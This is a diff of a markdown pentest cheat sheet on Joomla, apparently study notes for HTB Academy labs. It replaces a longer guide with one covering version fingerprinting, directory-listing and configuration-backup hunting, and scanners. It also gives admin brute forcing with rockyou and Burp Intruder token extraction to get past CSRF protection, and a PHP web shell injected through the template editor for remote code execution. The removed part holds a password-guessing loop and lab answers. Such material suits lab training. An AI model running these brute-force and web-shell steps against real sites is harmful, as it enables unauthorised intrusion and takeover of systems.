@@ -1,243 +1,160 @@
-# 🛰️ Common Security Issues
 
-## Installation Directory Exposure
-```bash
-# Check if installation directory exists (should be removed)
-curl -I http://target.com/installation/
 
-# If accessible, may reveal:
-# - Database configuration
-# - System information
-# - Installation logs
-```
+***
 
-## Configuration Backup Files
-```bash
-# Look for configuration backups
-curl -I http://target.com/configuration.php.bak
-curl -I http://target.com/configuration.php.old
-curl -I http://target.com/configuration.php~
-```
-
-## Directory Listing Vulnerabilities
-```bash
-# Test for directory listing on key folders
-directories=(
-    "/administrator/components/"
-    "/components/"
-    "/modules/"
-    "/plugins/"
-    "/templates/"
-    "/images/"
-    "/media/"
-)
-
-for dir in "${directories[@]}"; do
-    curl -s "http://target.com$dir" | grep -q "Index of" && echo "Directory listing: $dir"
-done
-```
-
-## Component-Specific Vulnerabilities
-```bash
-# Research component versions for CVEs
-curl -s http://target.com/administrator/components/com_admin/admin.xml | grep version
-curl -s http://target.com/components/com_content/ | grep -i version
-
-# Cross-reference with CVE databases
-# - JVN (Japan Vulnerability Notes)
-# - CVE Details
-# - Exploit-DB
-```
+# 🏢 Joomla CMS Discovery & Enumeration Cheat Sheet
 
 ---
 
-## 📈 Intelligence Gathering Workflow
-
-### Comprehensive Enumeration Checklist
-
-#### Phase 1: Initial Discovery
-- [ ] **Joomla Confirmation** - Meta tags, robots.txt, directory structure
-- [ ] **Version Detection** - README.txt, XML manifests, cache files
-- [ ] **Directory Listing** - Check for exposed directories
-- [ ] **Admin Panel Location** - Confirm administrator access
-
-#### Phase 2: Component Analysis
-- [ ] **Active Template** - Identification and version detection
-- [ ] **Component Discovery** - Enumerate installed components
-- [ ] **Plugin Enumeration** - System and content plugins
-- [ ] **Module Analysis** - Site and administrative modules
-
-#### Phase 3: Vulnerability Research
-- [ ] **CVE Mapping** - Map versions to known vulnerabilities
-- [ ] **Configuration Review** - Default settings and misconfigurations
-- [ ] **Extension Security** - Third-party component vulnerabilities
-
-#### Phase 4: Authentication Assessment
-- [ ] **Default Credentials** - Test common username/password combinations
-- [ ] **Brute Force Viability** - Assess account lockout policies
-- [ ] **Admin Access Methods** - Alternative authentication mechanisms
+> [!danger] 🚫 The "Generic Error" Trap (No User Enum)
+> **The Golden Rule of Joomla:** Unlike WordPress, Joomla's login page (`/administrator/index.php`) uses a **generic error message**: *"Username and password do not match or you do not have an account yet."*
+> 
+> It returns this exact same error for a **wrong password** AND a **fake username**. 
+> **Result:** You **cannot** enumerate usernames via the login portal. You are forced to target the default `admin` account or hunt for usernames via other means (like database leaks or author pages).
 
 ---
 
-## 📊 Global Joomla Statistics API
-
-### Version Distribution Analysis
-```bash
-# Query Joomla public statistics API
-curl -s https://developer.joomla.org/stats/cms_version | python3 -m json.tool
-
-# Analyze version distribution for targeting
-curl -s https://developer.joomla.org/stats/cms_version | jq '.data.cms_version'
-
-# Example output showing 2.7M+ installations:
-{
-    "data": {
-        "cms_version": {
-            "3.5": 13,
-            "3.6": 24.29,
-            "3.8": 18.84,
-            "3.9": 30.28,
-            "4.0": 1.52
-        },
-        "total": 2776276
-    }
-}
-```
-
-### Geographic and Technology Statistics
-```bash
-# Additional API endpoints for intelligence
-curl -s https://developer.joomla.org/stats/php_version | jq .
-curl -s https://developer.joomla.org/stats/db_type | jq .
-curl -s https://developer.joomla.org/stats/server_os | jq .
-```
+> [!success] 🔍 Manual Footprinting & Version Fingerprinting
+> Developers frequently forget to delete default installation files. These are your best friends for exact version fingerprinting.
+> 
+> **1. The XML Manifest (Most Accurate)**
+> ```bash
+> curl -s http://target.local/administrator/manifests/files/joomla.xml | xmllint --format -
+> # Look for the <version> tag in the XML output.
+> ```
+> 
+> **2. The Readme File (Fastest)**
+> ```bash
+> curl -s http://target.local/README.txt | head -n 5
+> ```
+> 
+> **3. The Cache XML File (Approximate)**
+> ```bash
+> curl -s http://target.local/plugins/system/cache/cache.xml | grep version
+> ```
+> 
+> **4. The Page Source & Robots**
+> ```bash
+> curl -s http://target.local/ | grep "Joomla"
+> curl -s http://target.local/robots.txt | grep "administrator"
+> ```
 
 ---
 
-## 🎮 HTB Academy Lab Solutions
-
-### Lab 1: Version Fingerprinting
-**Question:** "Fingerprint the Joomla version in use on http://app.inlanefreight.local (Format: x.x.x)"
-
-**Solution Methodology:**
-```bash
-# Method 1: XML Manifest (Most Accurate)
-curl -s http://app.inlanefreight.local/administrator/manifests/files/joomla.xml | grep -oP '<version>\K[^<]+'
-
-# Method 2: README.txt Analysis
-curl -s http://app.inlanefreight.local/README.txt | head -n 10 | grep -i version
-
-# Method 3: Cache XML File
-curl -s http://app.inlanefreight.local/plugins/system/cache/cache.xml | grep -oP 'version="[^"]*"'
-
-# Method 4: DroopeScan Verification
-droopescan scan joomla --url http://app.inlanefreight.local
-
-# Expected format: 3.9.4 (or similar version number)
-```
-
-### Lab 2: Admin Password Discovery
-**Question:** "Find the password for the admin user on http://app.inlanefreight.local"
-
-**Solution Methodology:**
-```bash
-# Method 1: Default Credentials Testing
-curl -X POST http://app.inlanefreight.local/administrator/index.php \
-  -d "username=admin&passwd=admin&task=login" \
-  -v
-
-# Method 2: Common Password List
-passwords=(
-    "admin"
-    "password" 
-    "123456"
-    "password123"
-    "admin123"
-)
-
-for pass in "${passwords[@]}"; do
-    response=$(curl -s -X POST "http://app.inlanefreight.local/administrator/index.php" \
-        -d "username=admin&passwd=$pass&task=login")
-    
-    if [[ $response != *"Username and password do not match"* ]]; then
-        echo "Found password: $pass"
-        break
-    fi
-done
-
-# Method 3: Custom Brute Force Script
-python3 joomla-brute.py -u http://app.inlanefreight.local \
-  -w /usr/share/metasploit-framework/data/wordlists/http_default_pass.txt \
-  -usr admin
-
-# Expected answer: admin (weak default configuration)
-```
+> [!tip] 🤖 Automated Enumeration Tools
+> Do not hunt for components manually; there are thousands of them. Use these dedicated scanners.
+> 
+> **Droopescan (Best for Versions & Interesting URLs)**
+> ```bash
+> sudo pip3 install droopescan
+> droopescan scan joomla --url http://target.local/
+> ```
+> 
+> **JoomlaScan (Best for Explorable Directories & Components)**
+> *Requires Python 2.7. Brute-forces component paths and looks for directory listing.*
+> ```bash
+> python2 -m pip install bs4
+> python2 joomlascan.py -u http://target.local
+> ```
+> *💡 Pro-Tip: If JoomlaScan finds an "Explorable Directory", browse to it manually! Look for `.sql` backups or exposed configuration files.*
 
 ---
 
-## 📝 Professional Documentation
-
-### Enumeration Findings Template
-```
-=== Joomla Discovery Report ===
-
-Target: [URL]
-Discovery Date: [DATE]
-
-== Core Information ==
-Joomla Version: [VERSION]
-Template: [TEMPLATE NAME] v[VERSION]
-Admin Panel: [URL/administrator/]
-
-== Installed Components ==
-[COMPONENT NAME] - [DISCOVERY METHOD]
-
-== System Modules ==
-[MODULE NAME] - [STATUS/VERSION]
-
-== Security Findings ==
-[HIGH/MEDIUM/LOW] - [VULNERABILITY DESCRIPTION]
-Evidence: [SCREENSHOT/REQUEST-RESPONSE]
-CVE: [IF APPLICABLE]
-
-== Recommended Actions ==
-1. [IMMEDIATE SECURITY UPDATES]
-2. [CONFIGURATION IMPROVEMENTS]
-3. [MONITORING RECOMMENDATIONS]
-```
+> [!warning] 📂 Directory Listing & Backup Hunting
+> Joomla's architecture relies heavily on `/components/`, `/modules/`, and `/plugins/`. If directory listing is enabled, these are goldmines.
+> 
+> ```bash
+> # Test for directory listing on key folders
+> directories=(
+>     "/administrator/components/"
+>     "/components/"
+>     "/modules/"
+>     "/plugins/"
+>     "/templates/"
+> )
+> 
+> for dir in "${directories[@]}"; do
+>     curl -s "http://target.local$dir" | grep -q "Index of" && echo "Vulnerable: $dir"
+> done
+> ```
+> 
+> **Hunt for Configuration Backups:**
+> ```bash
+> curl -I http://target.local/configuration.php.bak
+> curl -I http://target.local/configuration.php.old
+> curl -I http://target.local/configuration.php~
+> ```
 
 ---
 
-## 🛡️ Defensive Considerations
-
-### Security Hardening Recommendations
-```bash
-# Essential Joomla security steps
-1. Remove /installation/ directory after setup
-2. Rename /administrator/ directory to custom path
-3. Enable two-factor authentication
-4. Implement strong passwords and account policies
-5. Regular core and extension updates
-6. File permission hardening (644 for files, 755 for directories)
-```
-
-### Monitoring and Detection
-```bash
-# Log locations to monitor
-/logs/error.php          # Error logs
-/administrator/logs/     # Admin activity logs
-
-# File integrity monitoring
-find /administrator -name "*.php" -type f -exec md5sum {} \; > joomla_hashes.txt
-```
+> [!info] 🔐 Authentication & Brute Forcing
+> Because Joomla uses **CSRF tokens** and strict session management on its login page, raw `curl` bash loops will **fail 100% of the time** (the server will reject the request with "Session Expired"). Use tools that handle tokens automatically.
+> 
+> **Method 1: joomla-brute.py (Recommended)**
+> ```bash
+> sudo python3 joomla-brute.py -u http://target.local \
+>   -w /usr/share/wordlists/rockyou.txt -usr admin
+> ```
+> 
+> **Method 2: Burp Suite Intruder (The Pro Way)**
+> 1. Capture the login POST request in Burp.
+> 2. Send to Intruder.
+> 3. Set Payload position on the `passwd` parameter.
+> 4. Under "Options" -> "Grep - Extract", add a rule to fetch the hidden CSRF token from the response to bypass the protection.
 
 ---
 
-## 🚀 Next Steps
+> [!danger] ☠️ Post-Authentication (The "Inside Job")
+> If you successfully brute-force the `admin` credentials, you can achieve RCE without needing a CVE by abusing the built-in Template Editor.
+> 
+> **The Template Editor Method:**
+> 1. Log into `/administrator/`.
+> 2. Navigate to **System > Site Templates**.
+> 3. Select an **inactive** template (to avoid breaking the live site).
+> 4. Edit the `error.php` or `index.php` file.
+> 5. Inject a PHP web shell: `<?php system($_GET['cmd']); ?>`
+> 6. Trigger it by visiting the template's URL with `?cmd=id`.
 
-After Joomla enumeration, proceed to:
-1. **[Joomla Attacks & Exploitation](joomla-attacks.md)** - Weaponizing discovered vulnerabilities
-2. **[Component-Specific Attacks](joomla-component-attacks.md)** - Extension exploitation techniques
-3. **[Privilege Escalation](joomla-privilege-escalation.md)** - Administrative access and persistence
+---
 
-**💡 Key Takeaway:** Joomla enumeration requires systematic analysis of version indicators, component discovery, and security configuration assessment. While less common than WordPress, Joomla installations often contain unique vulnerabilities in custom components and configurations that reward thorough enumeration efforts.
+> [!info] 📊 Global Joomla Statistics API (Bonus Intel)
+> Joomla collects anonymous usage statistics. You can query their public API to see which versions and components are most common in the wild, helping you prioritize which CVEs to look for.
+> 
+> ```bash
+> # Query global CMS version distribution
+> curl -s https://developer.joomla.org/stats/cms_version | python3 -m json.tool
+> 
+> # Query PHP versions and DB types used by Joomla sites
+> curl -s https://developer.joomla.org/stats/php_version | jq .
+> curl -s https://developer.joomla.org/stats/db_type | jq .
+> ```
+
+---
+
+# 🧠 Mental Model
+
+> [!quote] 🎯 Think Like This
+> 
+> ```text
+> Identify CMS ➔ Grab Exact Version (XML/Readme) ➔ Hunt Components ➔ Brute Force 'admin'
+> ```
+> 
+> **Typical Workflow:**
+> 
+> ```bash
+> # 1. Confirm Joomla & grab version
+> curl -s http://target.local/administrator/manifests/files/joomla.xml | grep version
+> 
+> # 2. Scan for vulnerable components and explorable directories
+> droopescan scan joomla -u http://target.local
+> python2 joomlascan.py -u http://target.local
+> 
+> # 3. Search Exploit-DB for discovered components (e.g., com_joomgallery)
+> searchsploit joomla com_joomgallery
+> 
+> # 4. If no exploits, brute force the admin portal (handling CSRF tokens)
+> python3 joomla-brute.py -u http://target.local -w rockyou.txt -usr admin
+> ```
+
+***
+
